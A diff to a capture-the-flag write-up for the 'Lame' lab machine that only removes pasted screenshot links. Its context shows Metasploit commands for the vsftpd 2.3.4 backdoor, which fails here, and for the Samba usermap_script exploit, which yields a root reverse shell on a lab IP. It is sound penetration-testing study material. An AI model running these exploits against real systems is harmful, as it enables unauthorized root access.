@@ -42,8 +42,6 @@ Key findings:
 The two headline candidates are the **vsftpd 2.3.4** banner on port 21 and the
 **Samba 3.0.20** banner on ports 139/445.
 
-![[Pasted image 20260925224714.png]]
-
 ---
 
 ## Rabbit Hole — vsftpd 2.3.4 (CVE-2011-2523)
@@ -66,9 +64,6 @@ msf6 > use exploit/unix/ftp/vsftpd_234_backdoor
 msf6 exploit(unix/ftp/vsftpd_234_backdoor) > set RHOSTS 10.10.10.3
 msf6 exploit(unix/ftp/vsftpd_234_backdoor) > run
 ```
-
-![[Pasted image 20260925231939.png]]
-![[Pasted image 20260925232019.png]]
 
 **The exploit fails — no session is created.** This is expected on Lame: the backdoor
 port (6200) is filtered/firewalled, so even though the trigger fires, we can never reach
@@ -112,8 +107,6 @@ msf6 exploit(multi/samba/usermap_script) > run
 ```
 
 This time it opens a shell **as root**:
-
-![[Pasted image 20260925232914.png]]
 
 The payload here is a reverse shell. The module injects a username like
 ```
